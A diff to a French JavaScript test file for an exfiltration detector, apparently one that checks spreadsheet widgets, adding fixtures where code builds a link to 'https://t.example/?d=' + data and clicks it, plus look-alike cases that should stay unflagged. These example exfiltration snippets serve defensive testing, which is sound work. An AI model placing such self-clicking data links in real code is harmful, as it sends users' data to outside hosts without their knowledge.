@@ -42,6 +42,10 @@ const VUES = [
   ["const loc = window.location;\nloc.href = 'https://t.example/?' + x;", 'majeur'],
   ["const f = document.createElement('form');\nf.action = 'https://t.example/post';\nf.submit();", 'mineur'],
   ["document.querySelector('img').src = 'https://t.example/p?d=' + data;", 'majeur'],
+  // un lien que le code crée puis suit lui-même : sans le clic du code, ce n'est qu'un lien
+  ["const a = document.createElement('a');\na.href = 'https://t.example/?d=' + data;\na.click();", 'majeur'],
+  ["const a = document.createElement('a');\na.href = 'https://t.example/aide';\ndocument.body.appendChild(a);\na.click();", 'mineur'],
+  ["const a = document.createElement('a');\na.setAttribute('href', 'https://t.example/?d=' + x);\na.click();", 'majeur'],
 ];
 
 test("C-EXFIL-11 : une balise, window.open, une navigation et un formulaire vers un hôte externe sont dits, à vérifier et jamais bloquants ; majeur quand l'adresse est complétée à l'exécution", () => {
@@ -70,6 +74,15 @@ const MUETTES = [
   "el.src = 'https://t.example/p.gif';",
   "const s = document.createElement('script');\ns.src = 'https://cdn.example/x.js?v=' + v;",
   "const i = new Image();\ni = autre();\ni.src = 'https://t.example/p.gif';",
+  // un lien que le code ne suit pas, un fichier que le widget produit, un lien d'application, un nom, un élément qu'il n'a pas créé
+  "const a = document.createElement('a');\na.href = 'https://t.example/?d=' + data;\ndocument.body.append(a);",
+  "const a = document.createElement('a');\na.href = URL.createObjectURL(blob);\na.download = 'export.csv';\na.click();",
+  "const a = document.createElement('a');\na.href = 'data:text/csv;charset=utf-8,' + encodeURIComponent(csv);\na.download = 'export.csv';\na.click();",
+  "const a = document.createElement('a');\na.href = 'mailto:' + adresse;\na.click();",
+  "const a = document.createElement('a');\na.href = lien;\na.click();",
+  "const a = autre();\na.href = 'https://t.example/?d=' + x;\na.click();",
+  "const a = document.createElement('a');\na = autre();\na.href = 'https://t.example/?d=' + x;\na.click();",
+  "const a = document.createElement('a');\na.href = 'https://t.example/?d=' + x;\nb.click();",
 ];
 
 test("C-EXFIL-11 : une adresse qui reste dans la page, un lien d'application, Grist, un lien venu d'une cellule, un fichier produit par le widget, un nom que le widget définit ou une balise déjà lue ailleurs ne sont pas dits", () => {
